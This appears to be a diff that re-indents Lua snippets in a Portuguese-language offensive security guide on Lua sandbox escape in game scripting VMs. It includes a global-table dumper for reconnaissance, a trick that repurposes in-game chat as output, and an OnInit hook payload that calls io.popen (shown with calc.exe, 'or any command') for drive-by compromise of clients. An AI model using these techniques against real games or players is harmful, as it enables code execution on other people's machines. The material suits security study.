@@ -16,27 +16,27 @@ Ideias principais:
 ```lua
 -- Minimal _G dumper for any Lua sandbox with some output primitive `out`
 local function dump_globals(out)
-out("=== DUMPING _G ===")
-for k, v in pairs(_G) do
-out(tostring(k) .. " = " .. tostring(v))
-end
+  out("=== DUMPING _G ===")
+  for k, v in pairs(_G) do
+    out(tostring(k) .. " = " .. tostring(v))
+  end
 end
 ```
 - Se nenhuma função print() estiver disponível, reutilize canais dentro da VM. Exemplo de uma VM de script de housing de um MMO em que a saída do chat só funciona após uma chamada de som; o seguinte cria uma função de saída confiável:<sup>[[1]](#references)</sup>
 ```lua
 -- Build an output channel using in-game primitives
 local function ButlerOut(label)
--- Some engines require enabling an audio channel before speaking
-H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
-return function(msg)
-H.Say(label or 1, msg)
-end
+  -- Some engines require enabling an audio channel before speaking
+  H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
+  return function(msg)
+    H.Say(label or 1, msg)
+  end
 end
 
 function OnMenu(menuNum)
-if menuNum ~= 3 then return end
-local out = ButlerOut(1)
-dump_globals(out)
+  if menuNum ~= 3 then return end
+  local out = ButlerOut(1)
+  dump_globals(out)
 end
 ```
 Generalize este padrão para seu alvo: qualquer caixa de texto, toast, logger ou callback de UI que aceite strings pode atuar como stdout para reconhecimento.
@@ -62,7 +62,7 @@ Notas:
 Se a aplicação host envia scripts aos clientes e a VM expõe hooks de execução automática (por exemplo, OnInit/OnLoad/OnEnter), coloque seu payload nesse local para um comprometimento drive-by assim que o script for carregado:<sup>[[1]](#references)</sup>
 ```lua
 function OnInit()
-io.popen("calc.exe") -- or any command
+  io.popen("calc.exe") -- or any command
 end
 ```
 Qualquer callback equivalente (OnLoad, OnEnter etc.) generaliza esta técnica quando os scripts são transmitidos e executados automaticamente no client.
